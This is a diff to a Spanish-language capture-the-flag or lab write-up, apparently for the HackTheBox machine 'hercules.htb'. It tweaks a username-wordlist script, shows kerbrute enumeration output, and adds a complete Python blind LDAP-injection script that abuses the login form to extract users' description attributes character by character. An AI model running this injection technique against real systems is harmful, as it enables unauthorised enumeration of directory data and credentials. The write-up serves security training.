@@ -596,7 +596,7 @@ Con objeto de incrementar la cobertura de la enumeración, se procedió a genera
 ```bash
 #!/bin/bash
 
-ENTRADA="/usr/share/wordlists/seclists/Usernames/Names/Names.txt"
+ENTRADA="/usr/share/wordlists/seclists/Usernames/Names/names.txt"
 SALIDA="resultado.txt"
 > "$SALIDA"
 
@@ -664,3 +664,123 @@ Version: v1.0.3 (9dad6e1) - 12/26/26 - Ronnie Flathers @ropnop
 2026/12/26 18:16:23 >  Done! Tested 558220 usernames (34 valid) in 312.079 seconds
 ```
 
+Una vez identificados los atributos LDAP de interés y recopiladas nuevas referencias sobre las identidades existentes, se amplió la funcionalidad de la herramienta desarrollada en Python para facilitar el análisis individualizado de los valores asociados a dichos atributos. El procedimiento permitió examinar progresivamente la información accesible a través del comportamiento diferencial del punto de inyección, posibilitando la reconstrucción de determinados valores mediante la correlación de las respuestas obtenidas.
+
+```python
+from urllib.parse import quote
+from bs4 import BeautifulSoup
+import requests, urllib3, string
+from ldap3.utils.conv import escape_filter_chars
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+SUCCESS_INDICATOR = "Login attempt failed"
+
+USUARIOS = [
+    "adriana.i",
+    "angelo.o",
+    "ashley.b",
+    "bob.w",
+    "camilla.b",
+    "clarissa.c",
+    "elijah.m",
+    "fiona.c",
+    "harris.d",
+    "heather.s",
+    "jacob.b",
+    "jennifer.a",
+    "jessica.e",
+    "joel.c",
+    "johanna.f",
+    "johnathan.j",
+    "ken.w",
+    "mark.s",
+    "mikayla.a",
+    "natalie.a",
+    "nate.h",
+    "patrick.s",
+    "ramona.l",
+    "ray.n",
+    "rene.s",
+    "shae.j",
+    "stephanie.w",
+    "stephen.m",
+    "tanya.r",
+    "tish.c",
+    "vincent.g",
+    "will.s",
+    "zeke.s",
+]
+
+def get_token_and_cookie(session: requests.Session):
+    '''
+    Funcion para obtener el token anti-csrf y la cookie de sesion
+    '''
+    #<input name="__RequestVerificationToken" type="hidden" value="MjvBO7z2qyeZAbGfqX3h1pASNylz32RuFUXE83o01l04hLjMDsD1gl5xIHOMVYgjTzCqKxzH-bRU1HRiJPifc94Q2a52NYdjCetQPffh0Rs1" />
+    response = session.get(url='https://hercules.htb/login', verify=False, timeout=5)
+
+    filter = BeautifulSoup(response.text, "html.parser")
+    tag = filter.find("input", {"name":"__RequestVerificationToken"})
+    if tag and tag.has_attr("value"):
+        return tag.get("value"), response.cookies.get("__RequestVerificationToken")
+    return None, None
+
+
+def test_ldap_description(usuario:str,description_prefix=""):
+    '''
+    Evaluar el atributo LDAP description
+    '''
+    session = requests.Session()
+    token, cookie_session = get_token_and_cookie(session)
+    cookie_session_format = {"__RequestVerificationToken":cookie_session}
+
+    data_post = {
+        "__RequestVerificationToken":token,
+        "Username":quote(f"{usuario})(description={escape_filter_chars(description_prefix)}*"),
+        "Password":"test",
+        "RememberMe": "false"
+    }
+
+    try:
+        response = session.post(url='https://hercules.htb/login', cookies=cookie_session_format, data=data_post, verify=False, timeout=5)
+        return SUCCESS_INDICATOR in response.text
+    except requests.exceptions.RequestException as e:
+        print(f"Error en las peticionces web {e}")
+    return False
+
+def enumerate_description(usuario: str):
+    '''
+    Valida si los datos son correctos para el usuario solicitado y el atributo description
+    '''
+    if not test_ldap_description(usuario):
+        print(f"[-] El usuario {usuario} no tiene un atributo description")
+        return None
+    
+    print(f"[+] Buscando atributo description para el usuario {usuario}")
+    description = ""
+    while True:
+        for letter in string.printable[:-5]:
+            print(f"    [*] Extrayendo informacion de usuario {description}{letter}", end='\r')
+            if test_ldap_description(usuario, description+letter):
+                description+=letter
+                break
+        else:
+            break
+
+    if description:
+        print(f"    [!] Completado para el usuario {usuario} --> {description}")
+    else:
+        print(f"    [-] No se ha encontrado un resultado valido para este usuario --> {usuario}")
+
+def main():
+    try:
+        for usuario in USUARIOS:
+            enumerate_description(usuario)
+    except requests.exceptions.RequestException as e:
+        print(f"Error en las peticiones web {e}")
+
+if __name__ == '__main__':
+    try:
+        main()
+    except KeyboardInterrupt as e:
+        print("[+] Saliendo ...")
+```
